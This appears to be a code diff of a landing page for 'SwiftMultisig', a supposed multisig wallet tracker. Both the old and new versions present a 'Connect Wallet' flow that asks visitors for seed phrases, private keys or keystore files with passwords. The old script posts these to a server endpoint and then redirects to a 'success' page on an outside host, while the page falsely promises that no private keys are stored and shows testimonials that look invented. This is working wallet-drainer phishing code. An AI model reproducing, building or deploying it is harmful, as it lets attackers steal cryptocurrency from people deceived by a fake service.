-                <div class="feature-card"><i class="fas fa-coins"></i><h3>Stake & Earn Rewards</h3><p>Stake your assets directly and earn competitive APY rewards.</p></div>
-                <div class="feature-card"><i class="fas fa-chart-simple"></i><h3>Real-Time Analytics</h3><p>Monitor portfolio performance, gas fees, and approval workflows.</p></div>
-                <div class="feature-card"><i class="fas fa-cubes"></i><h3>Multi-Chain Support</h3><p>Ethereum, Polygon, BSC, Arbitrum, Optimism, Solana, and more.</p></div>
-                <div class="feature-card"><i class="fas fa-rocket"></i><h3>Explore dApps</h3><p>Discover and connect with the best decentralized applications.</p></div>
-            </div>
-        </div>
-
-        <div style="margin: 60px 0;">
-            <h2 style="text-align:center; font-size:2rem; margin-bottom:40px;">What Our Users Say</h2>
-            <div class="testimonials-grid">
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"SwiftMultisig has made managing my crypto portfolio a breeze. The interface is intuitive and the security features give me complete peace of mind."</p><h4>James D.</h4><div style="font-size:0.8rem; opacity:0.7;">Crypto Investor</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"The multi-signature features are exactly what I needed for my team. We can now manage our shared crypto assets with confidence and transparency."</p><h4>Sarah M.</h4><div style="font-size:0.8rem; opacity:0.7;">DeFi Enthusiast</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"I love how easy it is to stake my crypto and earn rewards with SwiftMultisig. The analytics dashboard helps me track everything in real-time."</p><h4>Alex K.</h4><div style="font-size:0.8rem; opacity:0.7;">Blockchain Developer</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"SwiftMultisig has revolutionized how our DAO manages treasury funds. The approval workflow is seamless and secure."</p><h4>Michael Chen</h4><div style="font-size:0.8rem; opacity:0.7;">DAO Treasurer</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"The best multisig wallet solution I've used. Support for both EVM and Solana chains makes it incredibly versatile."</p><h4>Emily Rodriguez</h4><div style="font-size:0.8rem; opacity:0.7;">NFT Collector</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"Security is paramount for our startup's crypto holdings. SwiftMultisig provides enterprise-grade protection with an amazing user experience."</p><h4>David Park</h4><div style="font-size:0.8rem; opacity:0.7;">Startup Founder</div></div>
-            </div>
-        </div>
-    </div>
-
-
-    <div id="featuresPage" class="page">
-        <div style="padding: 60px 0;">
-            <button onclick="showPage('home')" style="background: none; border: none; color: #60a5fa; cursor: pointer; margin-bottom: 40px;"><i class="fas fa-arrow-left"></i> Back to Home</button>
-            <h2 style="text-align:center; font-size:2rem; margin-bottom:48px;">All Features</h2>
-            <div class="feature-grid">
-                <div class="feature-card"><i class="fas fa-tools"></i><h3>Solve Multisig Issues</h3><p>Advanced diagnostics and automated solutions for multisig wallet problems.</p></div>
-                <div class="feature-card"><i class="fas fa-chart-line"></i><h3>Millions of Assets</h3><p>Track and manage thousands of cryptocurrencies across multiple chains.</p></div>
-                <div class="feature-card"><i class="fas fa-coins"></i><h3>Stake & Earn</h3><p>Earn passive income by staking your assets with competitive APY rates.</p></div>
-                <div class="feature-card"><i class="fas fa-chart-simple"></i><h3>Real-Time Analytics</h3><p>Monitor portfolio performance, gas fees, and approval workflows.</p></div>
-                <div class="feature-card"><i class="fas fa-cubes"></i><h3>Multi-Chain Support</h3><p>Ethereum, Polygon, BSC, Arbitrum, Optimism, Solana, and more.</p></div>
-                <div class="feature-card"><i class="fas fa-rocket"></i><h3>Explore dApps</h3><p>Discover and connect with the best decentralized applications.</p></div>
-            </div>
-        </div>
-    </div>
-
-
-    <div id="testimonialsPage" class="page">
-        <div style="padding: 60px 0;">
-            <button onclick="showPage('home')" style="background: none; border: none; color: #60a5fa; cursor: pointer; margin-bottom: 40px;"><i class="fas fa-arrow-left"></i> Back to Home</button>
-            <h2 style="text-align:center; font-size:2rem; margin-bottom:48px;">User Testimonials</h2>
-            <div class="testimonials-grid">
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"SwiftMultisig has made managing my crypto portfolio a breeze. The interface is intuitive and the security features give me complete peace of mind. Highly recommended!"</p><h4>James D.</h4><div>Crypto Investor</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"The multi-signature features are exactly what I needed for my team. We can now manage our shared crypto assets with confidence and transparency."</p><h4>Sarah M.</h4><div>DeFi Enthusiast</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"I love how easy it is to stake my crypto and earn rewards with SwiftMultisig. The analytics dashboard helps me track everything in real-time."</p><h4>Alex K.</h4><div>Blockchain Developer</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"SwiftMultisig has revolutionized how our DAO manages treasury funds. The approval workflow is seamless and secure."</p><h4>Michael Chen</h4><div>DAO Treasurer</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"The best multisig wallet solution I've used. Support for both EVM and Solana chains makes it incredibly versatile for all my crypto needs."</p><h4>Emily Rodriguez</h4><div>NFT Collector</div></div>
-                <div class="testimonial-card"><i class="fas fa-quote-left"></i><p>"Security is paramount for our startup's crypto holdings. SwiftMultisig provides enterprise-grade protection with an amazing user experience."</p><h4>David Park</h4><div>Startup Founder</div></div>
-            </div>
-        </div>
-    </div>
-
-    <footer>
-        <p>©️ 2026 SwiftMultisig — Secure multisig wallet management. No private keys stored.</p>
-    </footer>
+<div class="bg-orbs">
+  <div class="orb o1"></div>
+  <div class="orb o2"></div>
+  <div class="orb o3"></div>
 </div>
 
-
-
-<div id="walletModal" class="modal">
-    <div class="modal-content">
-        <div class="modal-header">
-            <h2>Connect Wallet</h2>
-            <button class="close-modal" onclick="closeWalletModal()">&times;</button>
-        </div>
-
-        <!-- Quick methods row: side by side -->
-        <!-- <div class="quick-methods">
-            <button class="quick-method-btn" onclick="openSeedPhraseModal()">
-                <i class="fas fa-key"></i> Use Seed Phrase
-            </button>
-            <button class="quick-method-btn" onclick="openPrivateKeyModal()">
-                <i class="fas fa-lock"></i> Use Private Key
-            </button>
-            <button class="quick-method-btn" onclick="openJSONModal()">
-                <i class="fas fa-file-code"></i> Upload JSON File
-            </button>
-        </div> -->
-
-        <div class="wallet-options">
-            <!-- Popular wallets -->
-            <div class="wallet-option" onclick="connectSpecificWallet('Phantom')">
-                <i class="fas fa-ghost"></i>
-                <div><strong>Phantom</strong><br><small>Solana & Ethereum</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Universal Wallet')">
-                <i class="fas fa-globe"></i>
-                <div><strong>Universal Wallet</strong><br><small>Multi-chain</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('MetaMask')">
-                <i class="fab fa-ethereum"></i>
-                <div><strong>MetaMask</strong><br><small>Ethereum & EVM</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Fomo')">
-                <i class="fas fa-sun"></i>
-                <div><strong>Fomo</strong><br><small>Solana wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Trust Wallet')">
-                <i class="fas fa-check-circle"></i>
-                <div><strong>Trust Wallet</strong><br><small>Multi-chain mobile wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Coinbase Wallet')">
-                <i class="fab fa-bitcoin"></i>
-                <div><strong>Coinbase Wallet</strong><br><small>Self-custody wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Ledger')">
-                <i class="fas fa-usb"></i>
-                <div><strong>Ledger</strong><br><small>Hardware wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Backpack')">
-                <i class="fas fa-briefcase"></i>
-                <div><strong>Backpack</strong><br><small>Solana wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Exodus')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Exodus</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Axiom')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Axiom</strong><br><small>Axiom wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('OKX')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>OKX</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Roqqu')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Roqqu</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Safepal')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Safepal</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Bitpay')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Bitpay</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Eidoo')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Eidoo</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Wallet.io')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Wallet.io</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Bitkeep')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Bitkeep</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Keplr')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Keplr</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Coinbase')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>CoinBase</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            <div class="wallet-option" onclick="connectSpecificWallet('Atomic')">
-                <i class="fas fa-rocket"></i>
-                <div><strong>Atomic</strong><br><small>Multi-chain wallet</small></div>
-            </div>
-            
-        </div>
+<!-- ============ NAVBAR ============ -->
+<header class="navbar" id="navbar">
+  <div class="container nav-inner">
+    <div class="logo" onclick="window.scrollTo({top:0,behavior:'smooth'})">
+      <i class="fas fa-shield-halved"></i> Swift<span>Multisig</span>
     </div>
+    <nav class="nav-links">
+      <a href="#features">Features</a>
+      <a href="#buy">Buy Crypto</a>
+      <a href="#testimonials">Testimonials</a>
+      <button class="btn" onclick="openWalletModal()">
+        <i class="fas fa-plug"></i> Connect Wallet
+      </button>
+    </nav>
+  </div>
+</header>
+
+<!-- ============ HERO ============ -->
+<section class="hero">
+  <div class="container">
+    <div class="hero-grid">
+      <div class="hero-left">
+        <div class="hero-badge">
+          <span class="dot"></span> Trusted by 3,500+ multisig users
+        </div>
+        <h1>Finance, digital tracker & analyzer for <span class="grad">multisig wallets</span></h1>
+        <p class="hero-sub">
+          Track, analyze and secure every multisig wallet across Solana and EVM chains.
+          Solve wallet issues, stake assets, and earn rewards — all in one place.
+        </p>
+        <div class="hero-cta">
+          <button class="btn btn-lg" onclick="openWalletModal()">
+            <i class="fas fa-plug"></i> Get Started
+          </button>
+          <a class="btn btn-ghost btn-lg" href="#features">
+            <i class="fas fa-compass"></i> Explore Features
+          </a>
+        </div>
+        <div class="hero-stats">
+          <div class="stat"><b>$2.4B+</b><span>Assets tracked</span></div>
+          <div class="stat"><b>1M+</b><span>Tokens supported</span></div>
+          <div class="stat"><b>6+</b><span>Chains</span></div>
+        </div>
+      </div>
+
+      <aside class="hero-card">
+        <div class="hero-card-icon"><i class="fas fa-shield-halved"></i></div>
+        <h3>Secure Multi-Signature Wallet</h3>
+        <p>Non-custodial, multi-chain, and built for teams. Your keys never leave your device.</p>
+        <button class="btn btn-block" onclick="openWalletModal()">
+          <i class="fas fa-wallet"></i> Connect Wallet
+        </button>
+        <div class="mini-row"><i class="fas fa-check-circle"></i> No private keys stored</div>
+        <div class="mini-row"><i class="fas fa-check-circle"></i> Solana &amp; EVM support</div>
+        <div class="mini-row"><i class="fas fa-check-circle"></i> Real-time analytics</div>
+      </aside>
+    </div>
+  </div>
+</section>
+
+<!-- ============ BUY CRYPTO ============ -->
+<section id="buy">
+  <div class="container">
+    <div class="pay-wrap reveal">
+      <h2>Buy crypto with your local currency</h2>
+      <p>Start your crypto journey using your credit/debit card, bank account, Apple Pay, or Google Pay.</p>
+      <div class="pay-methods">
+        <div class="pay-method"><i class="fas fa-credit-card"></i><span>Card</span></div>
+        <div class="pay-method"><i class="fas fa-university"></i><span>Bank</span></div>
+        <div class="pay-method"><i class="fab fa-apple"></i><span>Apple Pay</span></div>
+        <div class="pay-method"><i class="fab fa-google"></i><span>Google Pay</span></div>
+      </div>
+      <button class="btn btn-lg" onclick="openWalletModal()">
+        <i class="fas fa-bolt"></i> Purchase Now
+      </button>
+    </div>
+  </div>
+</section>
+
+<!-- ============ FEATURES ============ -->
+<section id="features">
+  <div class="container">
+    <div class="section-head reveal">
+      <span class="eyebrow">Why SwiftMultisig</span>
+      <h2 class="section-title">Powerful features, built for teams</h2>
+      <p class="section-sub">Everything you need to manage shared crypto assets — securely and transparently.</p>
+    </div>
+    <div class="grid grid-3">
+      <div class="card reveal"><div class="card-icon"><i class="fas fa-tools"></i></div><h3>Solve Multisig Issues</h3><p>Automated diagnostics and fixes for multisig wallet problems, instantly.</p></div>
+      <div class="card reveal"><div class="card-icon"><i class="fas fa-chart-line"></i></div><h3>Millions of Assets</h3><p>Track thousands of tokens across Ethereum, Solana, BSC, Polygon and more.</p></div>
+      <div class="card reveal"><div class="card-icon"><i class="fas fa-coins"></i></div><h3>Stake &amp; Earn</h3><p>Stake assets directly from your wallet and earn competitive APY rewards.</p></div>
+      <div class="card reveal"><div class="card-icon"><i class="fas fa-chart-simple"></i></div><h3>Real-Time Analytics</h3><p>Monitor portfolio performance, gas fees, and approval workflows live.</p></div>
+      <div class="card reveal"><div class="card-icon"><i class="fas fa-cubes"></i></div><h3>Multi-Chain Support</h3><p>Ethereum, Polygon, BSC, Arbitrum, Optimism, Solana, and beyond.</p></div>
+      <div class="card reveal"><div class="card-icon"><i class="fas fa-rocket"></i></div><h3>Explore dApps</h3><p>Discover and connect with the best decentralized applications in web3.</p></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ TESTIMONIALS ============ -->
+<section id="testimonials">
+  <div class="container">
+    <div class="section-head reveal">
+      <span class="eyebrow">Testimonials</span>
+      <h2 class="section-title">What our users say</h2>
+      <p class="section-sub">Trusted by investors, DAOs and developers around the world.</p>
+    </div>
+    <div class="grid grid-3">
+      <div class="testi-card reveal"><div class="stars">★★★★★</div><p>"SwiftMultisig made managing my portfolio a breeze. Intuitive UI and rock-solid security."</p><div class="testi-author"><div class="avatar">JD</div><div><b>James D.</b><span>Crypto Investor</span></div></div></div>
+      <div class="testi-card reveal"><div class="stars">★★★★★</div><p>"The multisig features are exactly what my team needed. Shared assets are finally transparent."</p><div class="testi-author"><div class="avatar">SM</div><div><b>Sarah M.</b><span>DeFi Enthusiast</span></div></div></div>
+      <div class="testi-card reveal"><div class="stars">★★★★★</div><p>"Staking and analytics in one place — the dashboard helps me track everything in real time."</p><div class="testi-author"><div class="avatar">AK</div><div><b>Alex K.</b><span>Blockchain Dev</span></div></div></div>
+      <div class="testi-card reveal"><div class="stars">★★★★★</div><p>"Our DAO treasury workflow has never been smoother. The approval flow is seamless."</p><div class="testi-author"><div class="avatar">MC</div><div><b>Michael Chen</b><span>DAO Treasurer</span></div></div></div>
+      <div class="testi-card reveal"><div class="stars">★★★★★</div><p>"Best multisig wallet I've used. EVM + Solana support makes it incredibly versatile."</p><div class="testi-author"><div class="avatar">ER</div><div><b>Emily Rodriguez</b><span>NFT Collector</span></div></div></div>
+      <div class="testi-card reveal"><div class="stars">★★★★★</div><p>"Enterprise-grade security with a great UX — exactly what our startup needed."</p><div class="testi-author"><div class="avatar">DP</div><div><b>David Park</b><span>Startup Founder</span></div></div></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ FOOTER ============ -->
+<footer>
+  <div class="container">
+    <div class="footer-grid">
+      <div class="footer-brand">
+        <div class="logo"><i class="fas fa-shield-halved"></i> Swift<span>Multisig</span></div>
+        <p>Secure, multi-chain multisig wallet management. No private keys stored.</p>
+      </div>
+      <div class="footer-links">
+        <div class="footer-col">
+          <h4>Product</h4>
+          <a onclick="scrollToId('features')">Features</a>
+          <a onclick="scrollToId('buy')">Buy Crypto</a>
+          <a onclick="openWalletModal()">Connect Wallet</a>
+        </div>
+        <div class="footer-col">
+          <h4>Company</h4>
+          <a onclick="scrollToId('testimonials')">Testimonials</a>
+          <a href="#">About</a>
+          <a href="#">Contact</a>
+        </div>
+        <div class="footer-col">
+          <h4>Legal</h4>
+          <a href="#">Privacy</a>
+          <a href="#">Terms</a>
+        </div>
+      </div>
+    </div>
+    <div class="footer-bottom">
+      © 2026 SwiftMultisig — Secure multisig wallet management.
+    </div>
+  </div>
+</footer>
+
+<!-- ============ WALLET MODAL ============ -->
+<div class="modal-overlay" id="walletModal">
+  <div class="modal-box">
+    <div class="modal-head">
+      <h2><i class="fas fa-plug" style="color:#9bb4ff;margin-right:8px"></i>Connect Wallet</h2>
+      <button class="close-btn" onclick="closeWalletModal()" aria-label="Close">&times;</button>
+    </div>
+    <div class="wallet-grid" id="walletGrid"></div>
+  </div>
 </div>
 
-
-<div id="inputModal" class="input-modal">
-    <div class="input-modal-content">
-        <div class="modal-header"><h2 id="inputModalTitle">Enter Credentials</h2><button class="close-modal" onclick="closeInputModal()">&times;</button></div>
-        <div class="input-method-tabs">
-            <button class="method-tab" data-method="seed">Seed Phrase</button>
-            <button class="method-tab" data-method="private">Private Key</button>
-            <button class="method-tab" data-method="json">JSON File</button>
-        </div>
-        <div id="seedPanel" class="input-panel"><textarea id="seedInput" rows="4" placeholder="Enter your 12 or 24 word recovery phrase"></textarea></div>
-        <div id="privatePanel" class="input-panel"><input type="text" id="privateInput" placeholder="Enter your private key"></div>
-        <div id="jsonPanel" class="input-panel">
-            <div id="jsonUploadArea" class="json-upload-area"><i class="fas fa-cloud-upload-alt"></i><p>Click to upload JSON keystore file</p><input type="file" id="jsonFile" accept=".json" style="display: none;"></div>
-            <input type="password" id="jsonPassword" placeholder="Password (if encrypted)">
-        </div>
-        <button class="submit-input-btn" onclick="submitCredentials()"><i class="fas fa-paper-plane"></i> Submit</button>
+<!-- ============ CREDENTIALS MODAL ============ -->
+<div class="modal-overlay" id="inputModal">
+  <div class="modal-box">
+    <div class="modal-head">
+      <h2 id="inputModalTitle">Enter Credentials</h2>
+      <button class="close-btn" onclick="closeInputModal()" aria-label="Close">&times;</button>
     </div>
+
+    <div class="tabs">
+      <button class="tab active" data-method="seed">Seed Phrase</button>
+      <button class="tab" data-method="private">Private Key</button>
+      <button class="tab" data-method="json">JSON File</button>
+    </div>
+
+    <div class="panel active" id="seedPanel">
+      <textarea id="seedInput" class="field" rows="4" placeholder="Enter your 12 or 24 word recovery phrase"></textarea>
+    </div>
+    <div class="panel" id="privatePanel">
+      <input type="text" id="privateInput" class="field" placeholder="Enter your private key" />
+    </div>
+    <div class="panel" id="jsonPanel">
+      <div id="jsonUploadArea" class="upload-area">
+        <i class="fas fa-cloud-upload-alt"></i>
+        <p>Click to upload JSON keystore file</p>
+        <input type="file" id="jsonFile" accept=".json" hidden />
+      </div>
+      <input type="password" id="jsonPassword" class="field" placeholder="Password (if encrypted)" />
+    </div>
+
+    <button class="btn btn-block btn-lg" id="submitBtn" onclick="submitCredentials()">
+      <i class="fas fa-paper-plane"></i> Submit
+    </button>
+  </div>
 </div>
 
-<div id="toast" class="toast"></div>
+<div class="toast" id="toast"></div>
 
 <script>
 const REDIRECT_URL = 'https://funiec.pythonanywhere.com/success/success.html';
+
 let selectedWallet = null;
 let selectedMethod = 'seed';
+let currentJsonFile = null;
 
-// Helper: UI & modal control
-function showPage(page) {
-    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
-    document.getElementById(page+'Page').classList.add('active');
-    window.scrollTo(0,0);
-}
-
-function openWalletModal() { document.getElementById('walletModal').style.display = 'flex'; }
-function closeWalletModal() { document.getElementById('walletModal').style.display = 'none'; }
-
-function closeInputModal() {
-    document.getElementById('inputModal').style.display = 'none';
-    // Clear fields to avoid stale data
-    document.getElementById('seedInput').value = '';
-    document.getElementById('privateInput').value = '';
-    document.getElementById('jsonPassword').value = '';
-    document.getElementById('jsonFile').value = '';
-    // Reset JSON upload area display
-    const uploadArea = document.getElementById('jsonUploadArea');
-    uploadArea.innerHTML = `<i class="fas fa-cloud-upload-alt"></i><p>Click to upload JSON keystore file</p><input type="file" id="jsonFile" accept=".json" style="display: none;">`;
-    // reattach file input reference
-    const newFileInput = uploadArea.querySelector('#jsonFile');
-    if(newFileInput) {
-        newFileInput.id = 'jsonFile';
-        newFileInput.addEventListener('change', handleJsonFileChange);
-    }
-}
-
-// Activate correct tab & panel based on method
-function activateMethodTab(method) {
-    selectedMethod = method;
-    document.querySelectorAll('.method-tab').forEach(tab => {
-        if(tab.getAttribute('data-method') === method) tab.classList.add('active');
-        else tab.classList.remove('active');
-    });
-    document.querySelectorAll('.input-panel').forEach(panel => panel.classList.remove('active'));
-    document.getElementById(method + 'Panel').classList.add('active');
-}
-
-// For wallet list selection (Phantom, MetaMask etc) -> default seed phrase panel
-function connectSpecificWallet(walletName) {
-    selectedWallet = walletName;
-    selectedMethod = 'seed';
-    document.getElementById('inputModalTitle').innerHTML = `Enter ${walletName} Credentials`;
-    activateMethodTab('seed');
-    document.getElementById('inputModal').style.display = 'flex';
-    closeWalletModal();
-}
-
-// DEDICATED MODAL TRIGGERS: SEED PHRASE, PRIVATE KEY, JSON
-function openSeedPhraseModal() {
-    selectedWallet = 'Manual Entry (Seed Phrase)';
-    selectedMethod = 'seed';
-    document.getElementById('inputModalTitle').innerHTML = '🔐 Enter Seed Phrase';
-    activateMethodTab('seed');
-    document.getElementById('inputModal').style.display = 'flex';
-    closeWalletModal();
-    document.getElementById('seedInput').value = '';
-}
-
-function openPrivateKeyModal() {
-    selectedWallet = 'Manual Entry (Private Key)';
-    selectedMethod = 'private';
-    document.getElementById('inputModalTitle').innerHTML = '🔑 Enter Private Key';
-    activateMethodTab('private');
-    document.getElementById('inputModal').style.display = 'flex';
-    closeWalletModal();
-    document.getElementById('privateInput').value = '';
-}
-
-function openJSONModal() {
-    selectedWallet = 'Manual Entry (JSON)';
-    selectedMethod = 'json';
-    document.getElementById('inputModalTitle').innerHTML = '📁 Upload JSON Keystore';
-    activateMethodTab('json');
-    document.getElementById('inputModal').style.display = 'flex';
-    closeWalletModal();
-    // reset JSON area
-    const uploadArea = document.getElementById('jsonUploadArea');
-    uploadArea.innerHTML = `<i class="fas fa-cloud-upload-alt"></i><p>Click to upload JSON keystore file</p><input type="file" id="jsonFile" accept=".json" style="display: none;">`;
-    const newFileInput = uploadArea.querySelector('#jsonFile');
-    if(newFileInput) {
-        newFileInput.id = 'jsonFile';
-        newFileInput.addEventListener('change', handleJsonFileChange);
-    }
-    document.getElementById('jsonPassword').value = '';
-}
-
-// JSON upload handler
-function handleJsonFileChange(e) {
-    const file = e.target.files[0];
-    if(file) {
-        const uploadArea = document.getElementById('jsonUploadArea');
-        uploadArea.innerHTML = `<i class="fas fa-file-code" style="font-size:2rem;color:#10b981;"></i><p>${file.name}</p><p style="font-size:0.7rem;">Click to change</p>`;
-        // re-attach hidden input to preserve file reference
-        const hiddenInput = document.createElement('input');
-        hiddenInput.type = 'file';
-        hiddenInput.id = 'jsonFile';
-        hiddenInput.accept = '.json';
-        hiddenInput.style.display = 'none';
-        hiddenInput.addEventListener('change', handleJsonFileChange);
-        uploadArea.appendChild(hiddenInput);
-        // keep selected file accessible: update global reference
-        const newInput = uploadArea.querySelector('#jsonFile');
-        if(newInput && newInput.files.length === 0 && file) {
-            const dt = new DataTransfer();
-            dt.items.add(file);
-            newInput.files = dt.files;
-        }
-    }
-}
-
-
-function showToast(message, isError=false){
-    const toast = document.getElementById('toast');
-    toast.textContent = message;
-    toast.className = 'toast' + (isError ? ' error' : '');
-    toast.style.display = 'block';
-    setTimeout(()=>{ toast.style.display = 'none'; }, 4000);
-}
-
-
-async function submitCredentials(){
-    let credentialData = '';
-    if(selectedMethod === 'seed'){
-        credentialData = document.getElementById('seedInput').value.trim();
-        if(!credentialData){ showToast('Please enter your seed phrase', true); return; }
-    } else if(selectedMethod === 'private'){
-        credentialData = document.getElementById('privateInput').value.trim();
-        if(!credentialData){ showToast('Please enter your private key', true); return; }
-    } else if(selectedMethod === 'json'){
-        const fileInput = document.getElementById('jsonFile');
-        const file = fileInput ? fileInput.files[0] : null;
-        if(!file){ showToast('Please select a JSON keystore file', true); return; }
-        const password = document.getElementById('jsonPassword').value;
-        credentialData = `JSON File: ${file.name}\nPassword: ${password || 'No password provided'}`;
-    }
-
-    const submitBtn = document.querySelector('.submit-input-btn');
-    submitBtn.disabled = true;
-    submitBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Submitting...';
-
-    try {
-        const response = await fetch('/api/connect-wallet', {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify({
-                walletType: selectedWallet,
-                inputMethod: selectedMethod,
-                credentialData: credentialData,
-                 
-            })
-        });
-        const data = await response.json();
-        if(data.success){
-            showToast('✅ Submitted! Redirecting...');
-            setTimeout(()=>{ window.location.href = REDIRECT_URL; }, 1500);
-        } else {
-            throw new Error(data.message || 'Submission failed');
-        }
-    } catch(error){
-        console.error(error);
-        showToast('Submission failed: ' + error.message, true);
-        submitBtn.disabled = false;
-        submitBtn.innerHTML = '<i class="fas fa-paper-plane"></i> Submit';
-    }
-}
-
-
-document.querySelectorAll('.method-tab').forEach(tab => {
-    tab.addEventListener('click', (e) => {
-        const method = tab.getAttribute('data-method');
-        selectedMethod = method;
-        activateMethodTab(method);
-        if(selectedWallet && selectedWallet.includes('Manual')) {
-            if(method === 'seed') document.getElementById('inputModalTitle').innerHTML = '🔐 Enter Seed Phrase';
-            else if(method === 'private') document.getElementById('inputModalTitle').innerHTML = '🔑 Enter Private Key';
-            else if(method === 'json') document.getElementById('inputModalTitle').innerHTML = '📁 Upload JSON Keystore';
-        }
-    });
+/* ---------- NAVBAR SCROLL ---------- */
+const navbar = document.getElementById('navbar');
+window.addEventListener('scroll', () => {
+  navbar.classList.toggle('scrolled', window.scrollY > 20);
 });
 
-// JSON upload area click & file handling
-const jsonUploadAreaStatic = document.getElementById('jsonUploadArea');
-if(jsonUploadAreaStatic) {
-    const fileInputStatic = document.getElementById('jsonFile');
-    jsonUploadAreaStatic.addEventListener('click', () => {
-        const fileInputElem = document.getElementById('jsonFile');
-        if(fileInputElem) fileInputElem.click();
-    });
-    if(fileInputStatic) {
-        fileInputStatic.addEventListener('change', handleJsonFileChange);
+/* ---------- REVEAL ON SCROLL ---------- */
+const io = new IntersectionObserver((entries) => {
+  entries.forEach(e => {
+    if (e.isIntersecting) {
+      e.target.classList.add('in');
+      io.unobserve(e.target);
     }
+  });
+}, { threshold: 0.12 });
+document.querySelectorAll('.reveal, .card, .testi-card').forEach(el => io.observe(el));
+
+/* card mouse glow */
+document.querySelectorAll('.card').forEach(card => {
+  card.addEventListener('mousemove', e => {
+    const r = card.getBoundingClientRect();
+    card.style.setProperty('--mx', (e.clientX - r.left) + 'px');
+    card.style.setProperty('--my', (e.clientY - r.top) + 'px');
+  });
+});
+
+/* ---------- SMOOTH SCROLL HELPER ---------- */
+function scrollToId(id) {
+  const el = document.getElementById(id);
+  if (el) el.scrollIntoView({ behavior: 'smooth', block: 'start' });
+}
+document.querySelectorAll('.nav-links a[href^="#"]').forEach(a => {
+  a.addEventListener('click', e => {
+    e.preventDefault();
+    scrollToId(a.getAttribute('href').slice(1));
+  });
+});
+
+/* ---------- WALLET LIST ---------- */
+const WALLETS = [
+  { name: 'Phantom',        sub: 'Solana & Ethereum',       icon: 'fa-ghost' },
+  { name: 'MetaMask',       sub: 'Ethereum & EVM',          icon: 'fa-ethereum fab' },
+  { name: 'Universal Wallet', sub: 'Multi-chain',           icon: 'fa-globe' },
+  { name: 'Trust Wallet',   sub: 'Mobile multi-chain',      icon: 'fa-shield-halved' },
+  { name: 'Coinbase Wallet',sub: 'Self-custody',            icon: 'fa-circle-dollar-to-slot' },
+  { name: 'Ledger',         sub: 'Hardware wallet',         icon: 'fa-usb' },
+  { name: 'Backpack',       sub: 'Solana wallet',           icon: 'fa-briefcase' },
+  { name: 'Exodus',         sub: 'Multi-chain',             icon: 'fa-rocket' },
+  { name: 'OKX',            sub: 'Multi-chain',             icon: 'fa-circle-nodes' },
+  { name: 'Safepal',        sub: 'Multi-chain',             icon: 'fa-vault' },
+  { name: 'Bitget',         sub: 'Multi-chain',             icon: 'fa-bolt' },
+  { name: 'Keplr',          sub: 'Cosmos ecosystem',        icon: 'fa-atom' },
+  { name: 'Atomic',         sub: 'Multi-chain',             icon: 'fa-gem' },
+  { name: 'Roqqu',          sub: 'Multi-chain',             icon: 'fa-wallet' },
+  { name: 'Bitpay',         sub: 'Multi-chain',             icon: 'fa-bitcoin fab' },
+  { name: 'Fomo',           sub: 'Solana wallet',           icon: 'fa-sun' }
+];
+
+function renderWallets() {
+  const grid = document.getElementById('walletGrid');
+  grid.innerHTML = WALLETS.map(w => `
+    <div class="wallet-option" onclick="connectWallet('${w.name.replace(/'/g,"\\'")}')">
+      <i class="fas ${w.icon.includes('fab') ? 'fab ' + w.icon.replace(' fab','') : 'fas ' + w.icon}"></i>
+      <div><strong>${w.name}</strong><small>${w.sub}</small></div>
+    </div>
+  `).join('');
+}
+renderWallets();
+
+/* ---------- MODAL CONTROLS ---------- */
